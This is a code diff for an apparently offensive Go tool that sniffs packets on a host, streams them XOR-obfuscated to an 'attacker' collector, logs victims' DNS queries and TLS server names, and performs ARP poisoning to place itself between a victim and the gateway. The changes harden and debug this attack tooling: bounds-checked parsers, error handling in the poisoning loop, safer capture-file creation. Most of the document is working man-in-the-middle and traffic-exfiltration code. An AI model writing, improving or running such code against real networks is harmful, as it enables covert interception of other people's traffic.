@@ -22,6 +22,7 @@ import (
 	"net"
 	"os"
 	"os/signal"
+	"path/filepath"
 	"strings"
 	"syscall"
 	"time"
@@ -62,7 +63,14 @@ func xorBytes(b []byte) {
 }
 
 func writeMsg(w io.Writer, hdr []byte, payload []byte) error {
-	total := 6 + len(hdr) + len(payload)
+	if len(hdr) > int(^uint16(0)) {
+		return fmt.Errorf("header too large: %d bytes", len(hdr))
+	}
+	total64 := int64(6) + int64(len(hdr)) + int64(len(payload))
+	if total64 > int64(maxMsg) {
+		return fmt.Errorf("message too large: %d bytes (maximum %d)", total64, maxMsg)
+	}
+	total := int(total64)
 	buf := make([]byte, 6, total)
 	binary.BigEndian.PutUint32(buf[0:4], uint32(total))
 	binary.BigEndian.PutUint16(buf[4:6], uint16(len(hdr)))
@@ -73,8 +81,25 @@ func writeMsg(w io.Writer, hdr []byte, payload []byte) error {
 		xorBytes(p)
 		buf = append(buf, p...)
 	}
-	_, err := w.Write(buf)
-	return err
+	return writeAll(w, buf)
+}
+
+// writeAll handles writers that accept only part of a buffer per call.
+func writeAll(w io.Writer, buf []byte) error {
+	for len(buf) > 0 {
+		n, err := w.Write(buf)
+		if n < 0 || n > len(buf) {
+			return fmt.Errorf("invalid write count %d for %d-byte buffer", n, len(buf))
+		}
+		buf = buf[n:]
+		if err != nil {
+			return err
+		}
+		if n == 0 {
+			return io.ErrShortWrite
+		}
+	}
+	return nil
 }
 
 func readMsg(r *bufio.Reader) (hdr []byte, payload []byte, err error) {
@@ -235,16 +260,17 @@ func sniffOnce(ifaceName, attacker, outPcap, filter string, snaplen int32) error
 	var pw *pcapgo.Writer
 	var pf *os.File
 	if outPcap != "" {
-		pf, err = os.Create(outPcap)
+		var capturePath string
+		pf, capturePath, err = createCaptureFile(outPcap, time.Now())
 		if err != nil {
-			return err
+			return fmt.Errorf("create local pcap: %w", err)
 		}
 		defer pf.Close()
 		pw = pcapgo.NewWriter(pf)
 		if err := pw.WriteFileHeader(uint32(snaplen), lt); err != nil {
-			return err
+			return fmt.Errorf("write local pcap header: %w", err)
 		}
-		log.Printf("[*] writing local pcap: %s", outPcap)
+		log.Printf("[*] writing local pcap: %s", capturePath)
 	}
 
 	var conn net.Conn
@@ -290,13 +316,16 @@ func sniffOnce(ifaceName, attacker, outPcap, filter string, snaplen int32) error
 				continue
 			}
 			n++
-			ci := pkt.Metadata().CaptureInfo
-			ts := ci.Timestamp
+			rawCI := pkt.Metadata().CaptureInfo
+			ts := rawCI.Timestamp
 			if ts.IsZero() {
 				ts = time.Now()
 			}
+			ci := newCaptureInfo(ts, len(data), int64(rawCI.Length))
 			if pw != nil {
-				_ = pw.WritePacket(gopacket.CaptureInfo{Timestamp: ts, CaptureLength: len(data), Length: ci.Length}, data)
+				if err := pw.WritePacket(ci, data); err != nil {
+					return fmt.Errorf("local pcap write: %w", err)
+				}
 			}
 			if conn != nil {
 				m, _ := json.Marshal(pktMeta{Ts: ts.UnixNano(), OrigLen: int64(ci.Length)})
@@ -308,25 +337,74 @@ func sniffOnce(ifaceName, attacker, outPcap, filter string, snaplen int32) error
 	}
 }
 
-func pickIface() (string, error) {
-	if _, err := pcap.OpenLive("any", 1, false, time.Millisecond); err == nil {
-		return "any", nil
+func newCaptureInfo(ts time.Time, captured int, original int64) gopacket.CaptureInfo {
+	originalLength := captured
+	// A truncated capture has a smaller captured length, never a larger one.
+	// Also reject values that cannot be represented by CaptureInfo.Length.
+	if original >= int64(captured) && original > 0 && original <= int64(^uint32(0)) && int64(int(original)) == original {
+		originalLength = int(original)
 	}
+	return gopacket.CaptureInfo{
+		Timestamp:     ts,
+		CaptureLength: captured,
+		Length:        originalLength,
+	}
+}
+
+// createCaptureFile never truncates an existing capture. If the requested
+// path already exists (including after an automatic reconnect), it chooses a
+// session-specific sibling using exclusive creation.
+func createCaptureFile(requested string, now time.Time) (*os.File, string, error) {
+	f, err := os.OpenFile(requested, os.O_WRONLY|os.O_CREATE|os.O_EXCL, 0o600)
+	if err == nil {
+		return f, requested, nil
+	}
+	if !os.IsExist(err) {
+		return nil, "", err
+	}
+
+	ext := filepath.Ext(requested)
+	stem := strings.TrimSuffix(requested, ext)
+	stamp := now.UTC().Format("20060102T150405.000000000Z")
+	for sequence := 0; ; sequence++ {
+		suffix := stamp
+		if sequence > 0 {
+			suffix = fmt.Sprintf("%s-%d", stamp, sequence)
+		}
+		candidate := stem + "-" + suffix + ext
+		f, err = os.OpenFile(candidate, os.O_WRONLY|os.O_CREATE|os.O_EXCL, 0o600)
+		if err == nil {
+			return f, candidate, nil
+		}
+		if !os.IsExist(err) {
+			return nil, "", err
+		}
+	}
+}
+
+func pickIface() (string, error) {
 	devs, err := pcap.FindAllDevs()
 	if err != nil {
 		return "", err
 	}
+	return chooseIface(devs)
+}
+
+func chooseIface(devs []pcap.Interface) (string, error) {
 	for _, d := range devs {
-		if d.Name == "lo" {
+		// "any" is a Linux cooked-capture pseudo-device, not an Ethernet
+		// interface on which ARP can be performed. Loopback has no ARP either.
+		if d.Name == "" || d.Name == "any" || d.Name == "lo" {
 			continue
 		}
 		for _, a := range d.Addresses {
-			if a.IP != nil && a.IP.To4() != nil {
-				return d.Name, nil
+			if a.IP == nil || a.IP.To4() == nil || a.IP.IsLoopback() || a.IP.IsUnspecified() {
+				continue
 			}
+			return d.Name, nil
 		}
 	}
-	return "", fmt.Errorf("no usable interface found; pass -i")
+	return "", fmt.Errorf("no usable non-loopback IPv4 interface found; pass -i")
 }
 
 func hostName() string {
@@ -386,10 +464,9 @@ func handleImplant(conn net.Conn, outDir string) {
 	}
 
 	lt := layers.LinkType(hello.LinkType)
-	fname := fmt.Sprintf("%s/%s-%s-%d.pcap", outDir, sanitize(hello.Host), sanitize(conn.RemoteAddr().String()), time.Now().Unix())
-	f, err := os.Create(fname)
+	f, fname, err := createCollectorFile(outDir, hello.Host, conn.RemoteAddr().String(), time.Now())
 	if err != nil {
-		log.Printf("[-] create %s: %v", fname, err)
+		log.Printf("[-] create collector pcap for %s: %v", conn.RemoteAddr(), err)
 		return
 	}
 	defer f.Close()
@@ -423,14 +500,29 @@ func handleImplant(conn net.Conn, outDir string) {
 		if m.Ts != 0 {
 			ts = time.Unix(0, m.Ts)
 		}
-		olen := int(m.OrigLen)
-		if olen <= 0 || olen > len(payload) {
-			olen = len(payload)
-		}
-		if err := w.WritePacket(gopacket.CaptureInfo{Timestamp: ts, CaptureLength: len(payload), Length: olen}, payload); err != nil {
+		ci := newCaptureInfo(ts, len(payload), m.OrigLen)
+		if err := w.WritePacket(ci, payload); err != nil {
 			log.Printf("[-] pcap write: %v", err)
 		}
 		inspect(payload, lt)
+	}
+}
+
+func createCollectorFile(outDir, host, remote string, now time.Time) (*os.File, string, error) {
+	stamp := now.UTC().Format("20060102T150405.000000000Z")
+	base := filepath.Join(outDir, fmt.Sprintf("%s-%s-%s", sanitize(host), sanitize(remote), stamp))
+	for sequence := 0; ; sequence++ {
+		fname := base + ".pcap"
+		if sequence > 0 {
+			fname = fmt.Sprintf("%s-%d.pcap", base, sequence)
+		}
+		f, err := os.OpenFile(fname, os.O_WRONLY|os.O_CREATE|os.O_EXCL, 0o600)
+		if err == nil {
+			return f, fname, nil
+		}
+		if !os.IsExist(err) {
+			return nil, "", err
+		}
 	}
 }
 
@@ -466,20 +558,26 @@ func inspect(frame []byte, lt layers.LinkType) {
 		return
 	}
 	payload := al.Payload()
-	if len(payload) < 6 {
+
+	// DNS is handled before the generic application-payload size check. UDP's
+	// application payload is the DNS message; TCP DNS has a two-byte length
+	// prefix. In both cases al.Payload(), not al.LayerContents(), is the data.
+	if udp, ok := tl.(*layers.UDP); ok && (udp.SrcPort == 53 || udp.DstPort == 53) {
+		names, err := dnsQuestionNames(payload, false)
+		if err == nil && len(names) > 0 {
+			log.Printf("[dns] %s -> %s | %s", src, dst, strings.Join(names, ","))
+		}
+		return
+	}
+	if tcp, ok := tl.(*layers.TCP); ok && (tcp.SrcPort == 53 || tcp.DstPort == 53) {
+		names, err := dnsQuestionNames(payload, true)
+		if err == nil && len(names) > 0 {
+			log.Printf("[dns] %s -> %s | %s", src, dst, strings.Join(names, ","))
+		}
 		return
 	}
 
-	// DNS queries (useful for exfil detection too)
-	if udp, ok := tl.(*layers.UDP); ok && (udp.SrcPort == 53 || udp.DstPort == 53) {
-		var dns layers.DNS
-		if err := dns.DecodeFromBytes(al.LayerContents(), gopacket.NilDecodeFeedback); err == nil && len(dns.Questions) > 0 {
-			names := make([]string, 0, len(dns.Questions))
-			for _, q := range dns.Questions {
-				names = append(names, string(q.Name))
-			}
-			log.Printf("[dns] %s -> %s | %s", src, dst, strings.Join(names, ","))
-		}
+	if len(payload) < 6 {
 		return
 	}
 
@@ -520,40 +618,146 @@ func inspect(frame []byte, lt layers.LinkType) {
 	}
 }
 
-// minimal TLS ClientHello SNI parser (record must start at payload[0])
+func dnsQuestionNames(data []byte, tcp bool) ([]string, error) {
+	if tcp {
+		if len(data) < 2 {
+			return nil, io.ErrUnexpectedEOF
+		}
+		messageLength := int(binary.BigEndian.Uint16(data[:2]))
+		if messageLength == 0 {
+			return nil, fmt.Errorf("empty TCP DNS message")
+		}
+		if messageLength > len(data)-2 {
+			return nil, io.ErrUnexpectedEOF
+		}
+		data = data[2 : 2+messageLength]
+	}
+
+	var dns layers.DNS
+	if err := dns.DecodeFromBytes(data, gopacket.NilDecodeFeedback); err != nil {
+		return nil, fmt.Errorf("decode DNS: %w", err)
+	}
+	names := make([]string, 0, len(dns.Questions))
+	for _, q := range dns.Questions {
+		names = append(names, string(q.Name))
+	}
+	return names, nil
+}
+
+// extractSNI parses the first complete TLS record and ClientHello handshake.
+// Every packet-controlled length is checked before advancing or slicing.
+// Fragmented ClientHello messages are left for TCP stream reassembly.
 func extractSNI(p []byte) string {
-	if len(p) < 44 || p[0] != 0x16 || p[1] != 0x03 || p[5] != 0x01 {
+	if len(p) < 5 || p[0] != 0x16 || p[1] != 0x03 {
 		return ""
 	}
-	sidLen := int(p[43])
-	i := 44 + sidLen
-	if i+2 > len(p) {
+	recordLength := int(binary.BigEndian.Uint16(p[3:5]))
+	if recordLength < 4 || recordLength > len(p)-5 {
 		return ""
 	}
-	csLen := int(binary.BigEndian.Uint16(p[i : i+2]))
-	i += 2 + csLen
-	if i+1 > len(p) {
+	record := p[5 : 5+recordLength]
+	if record[0] != 0x01 { // ClientHello
 		return ""
 	}
-	i += int(p[i]) + 1 // compression methods
-	if i+2 > len(p) {
+	handshakeLength := int(record[1])<<16 | int(record[2])<<8 | int(record[3])
+	if handshakeLength > len(record)-4 {
 		return ""
 	}
-	extLen := int(binary.BigEndian.Uint16(p[i : i+2]))
+	hello := record[4 : 4+handshakeLength]
+	if len(hello) < 34 { // legacy_version + random
+		return ""
+	}
+	i := 34
+
+	// Session ID.
+	if i >= len(hello) {
+		return ""
+	}
+	sessionLength := int(hello[i])
+	i++
+	if sessionLength > len(hello)-i {
+		return ""
+	}
+	i += sessionLength
+
+	// Cipher suites.
+	if len(hello)-i < 2 {
+		return ""
+	}
+	cipherSuitesLength := int(binary.BigEndian.Uint16(hello[i : i+2]))
 	i += 2
-	end := i + extLen
-	for i+4 <= end && i+4 <= len(p) {
-		et := binary.BigEndian.Uint16(p[i : i+2])
-		el := int(binary.BigEndian.Uint16(p[i+2 : i+4]))
-		i += 4
-		if et == 0x0000 { // server_name
-			if i+5+int(binary.BigEndian.Uint16(p[i+3:i+5])) <= len(p) {
-				nameLen := int(binary.BigEndian.Uint16(p[i+3 : i+5]))
-				return string(p[i+5 : i+5+nameLen])
-			}
+	if cipherSuitesLength == 0 || cipherSuitesLength%2 != 0 || cipherSuitesLength > len(hello)-i {
+		return ""
+	}
+	i += cipherSuitesLength
+
+	// Compression methods.
+	if i >= len(hello) {
+		return ""
+	}
+	compressionLength := int(hello[i])
+	i++
+	if compressionLength == 0 || compressionLength > len(hello)-i {
+		return ""
+	}
+	i += compressionLength
+
+	// Extensions are optional, but if present their length must be exact.
+	if i == len(hello) {
+		return ""
+	}
+	if len(hello)-i < 2 {
+		return ""
+	}
+	extensionsLength := int(binary.BigEndian.Uint16(hello[i : i+2]))
+	i += 2
+	if extensionsLength != len(hello)-i {
+		return ""
+	}
+	end := len(hello)
+	for i < end {
+		if end-i < 4 {
 			return ""
 		}
-		i += el
+		extensionType := binary.BigEndian.Uint16(hello[i : i+2])
+		extensionLength := int(binary.BigEndian.Uint16(hello[i+2 : i+4]))
+		i += 4
+		if extensionLength > end-i {
+			return ""
+		}
+		extension := hello[i : i+extensionLength]
+		i += extensionLength
+		if extensionType == 0x0000 {
+			return parseServerNameExtension(extension)
+		}
+	}
+	return ""
+}
+
+func parseServerNameExtension(extension []byte) string {
+	if len(extension) < 2 {
+		return ""
+	}
+	listLength := int(binary.BigEndian.Uint16(extension[:2]))
+	if listLength != len(extension)-2 {
+		return ""
+	}
+	list := extension[2:]
+	for len(list) > 0 {
+		if len(list) < 3 {
+			return ""
+		}
+		nameType := list[0]
+		nameLength := int(binary.BigEndian.Uint16(list[1:3]))
+		list = list[3:]
+		if nameLength == 0 || nameLength > len(list) {
+			return ""
+		}
+		name := list[:nameLength]
+		list = list[nameLength:]
+		if nameType == 0x00 { // host_name
+			return string(name)
+		}
 	}
 	return ""
 }
@@ -613,6 +817,9 @@ func runARP(args []string) {
 		fs.Usage()
 		os.Exit(1)
 	}
+	if err := validateARPInterval(*period); err != nil {
+		log.Fatal(err)
+	}
 	if *ifaceName == "" {
 		var err error
 		ifaceName2, err := pickIface()
@@ -669,13 +876,21 @@ func runARP(args []string) {
 	stop := make(chan os.Signal, 1)
 	signal.Notify(stop, syscall.SIGINT, syscall.SIGTERM)
 
-	poison := func() {
+	poison := func() error {
 		// victim: "gateway is at me"
-		sendARP(h, myMAC, victimMAC, gwIP, myMAC, victimIP, victimMAC, layers.ARPReply)
+		if err := sendARP(h, myMAC, victimMAC, gwIP, myMAC, victimIP, victimMAC, layers.ARPReply); err != nil {
+			return fmt.Errorf("send victim poison: %w", err)
+		}
 		// gateway: "victim is at me"
-		sendARP(h, myMAC, gwMAC, victimIP, myMAC, gwIP, gwMAC, layers.ARPReply)
+		if err := sendARP(h, myMAC, gwMAC, victimIP, myMAC, gwIP, gwMAC, layers.ARPReply); err != nil {
+			return fmt.Errorf("send gateway poison: %w", err)
+		}
+		return nil
 	}
-	poison()
+	if err := poison(); err != nil {
+		log.Printf("[-] initial poisoning failed: %v", err)
+		return
+	}
 	log.Printf("[+] poisoning %s <-> %s ; Ctrl-C to restore", victimIP, gwIP)
 
 	t := time.NewTicker(*period)
@@ -683,21 +898,51 @@ func runARP(args []string) {
 	for {
 		select {
 		case <-t.C:
-			poison()
+			if err := poison(); err != nil {
+				log.Printf("[-] poisoning failed: %v", err)
+			}
 		case <-stop:
-			log.Printf("[*] restoring ARP caches ...")
+			log.Printf("[*] attempting ARP cache restoration ...")
+			restoreFailed := false
 			for i := 0; i < 5; i++ {
-				sendARP(h, myMAC, victimMAC, gwIP, gwMAC, victimIP, victimMAC, layers.ARPReply)
-				sendARP(h, myMAC, gwMAC, victimIP, victimMAC, gwIP, gwMAC, layers.ARPReply)
+				if err := sendARP(h, myMAC, victimMAC, gwIP, gwMAC, victimIP, victimMAC, layers.ARPReply); err != nil {
+					log.Printf("[-] restore victim (attempt %d): %v", i+1, err)
+					restoreFailed = true
+				}
+				if err := sendARP(h, myMAC, gwMAC, victimIP, victimMAC, gwIP, gwMAC, layers.ARPReply); err != nil {
+					log.Printf("[-] restore gateway (attempt %d): %v", i+1, err)
+					restoreFailed = true
+				}
 				time.Sleep(200 * time.Millisecond)
 			}
-			log.Printf("[+] restored, bye")
+			if restoreFailed {
+				log.Printf("[!] restoration attempted with errors; verify victim and gateway ARP caches")
+			} else {
+				log.Printf("[+] restoration packets sent; verify victim and gateway ARP caches")
+			}
 			return
 		}
 	}
 }
 
-func sendARP(h *pcap.Handle, ethSrc, ethDst net.HardwareAddr, senderIP net.IP, senderMAC net.HardwareAddr, targetIP net.IP, targetMAC net.HardwareAddr, op uint16) {
+func validateARPInterval(interval time.Duration) error {
+	if interval <= 0 {
+		return fmt.Errorf("poison interval must be greater than zero (got %s)", interval)
+	}
+	return nil
+}
+
+type packetWriter interface {
+	WritePacketData([]byte) error
+}
+
+func sendARP(w packetWriter, ethSrc, ethDst net.HardwareAddr, senderIP net.IP, senderMAC net.HardwareAddr, targetIP net.IP, targetMAC net.HardwareAddr, op uint16) error {
+	if len(ethSrc) != 6 || len(ethDst) != 6 || len(senderMAC) != 6 || len(targetMAC) != 6 {
+		return fmt.Errorf("ARP Ethernet addresses must be 6 bytes")
+	}
+	if senderIP.To4() == nil || targetIP.To4() == nil {
+		return fmt.Errorf("ARP protocol addresses must be IPv4")
+	}
 	eth := &layers.Ethernet{
 		EthernetType: layers.EthernetTypeARP,
 		SrcMAC:       ethSrc,
@@ -710,16 +955,19 @@ func sendARP(h *pcap.Handle, ethSrc, ethDst net.HardwareAddr, senderIP net.IP, s
 		ProtAddressSize:   4,
 		Operation:         op,
 		SourceHwAddress:   senderMAC,
-		SourceProtAddress: senderIP,
+		SourceProtAddress: senderIP.To4(),
 		DstHwAddress:      targetMAC,
-		DstProtAddress:    targetIP,
+		DstProtAddress:    targetIP.To4(),
 	}
 	buf := gopacket.NewSerializeBuffer()
 	opts := gopacket.SerializeOptions{FixLengths: true}
 	if err := gopacket.SerializeLayers(buf, opts, eth, arp); err != nil {
-		return
+		return fmt.Errorf("serialize ARP packet: %w", err)
 	}
-	h.WritePacketData(buf.Bytes())
+	if err := w.WritePacketData(buf.Bytes()); err != nil {
+		return fmt.Errorf("transmit ARP packet: %w", err)
+	}
+	return nil
 }
 
 func resolveMAC(ifaceName string, myMAC net.HardwareAddr, myIP, target net.IP) (net.HardwareAddr, error) {
@@ -735,7 +983,9 @@ func resolveMAC(ifaceName string, myMAC net.HardwareAddr, myIP, target net.IP) (
 
 	src := gopacket.NewPacketSource(h, layers.LinkTypeEthernet)
 	for time.Now().Before(deadline) {
-		sendARP(h, myMAC, bcast, myIP, myMAC, target, zero, layers.ARPRequest)
+		if err := sendARP(h, myMAC, bcast, myIP, myMAC, target, zero, layers.ARPRequest); err != nil {
+			return nil, fmt.Errorf("send ARP request for %s: %w", target, err)
+		}
 		pkt, err := src.NextPacket()
 		if err != nil {
 			continue // read timeout -> resend
